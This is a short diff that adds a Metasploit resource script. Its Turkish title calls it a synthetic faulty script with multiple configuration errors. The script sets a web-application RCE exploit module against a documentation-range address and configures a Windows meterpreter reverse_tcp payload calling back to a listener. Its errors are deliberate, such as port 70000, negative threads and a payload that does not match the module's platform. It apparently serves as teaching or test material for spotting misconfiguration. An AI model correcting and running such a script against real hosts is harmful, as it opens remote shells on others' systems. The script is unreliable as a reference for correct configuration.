@@ -1,0 +1,12 @@
+# Sentetik Hatalı Kaynak Betiği (Resource Script) - Çoklu Yapılandırma Hataları
+workspace default
+use exploit/unix/webapp/sample_cms_rce
+set RHOSTS 203.0.113.45
+set RPORT 70000
+set SSL true
+set TARGETURI login.php
+set PAYLOAD windows/x64/meterpreter/reverse_tcp
+set LHOST 192.168.56.10
+set LPORT 443
+set THREADS -4
+run
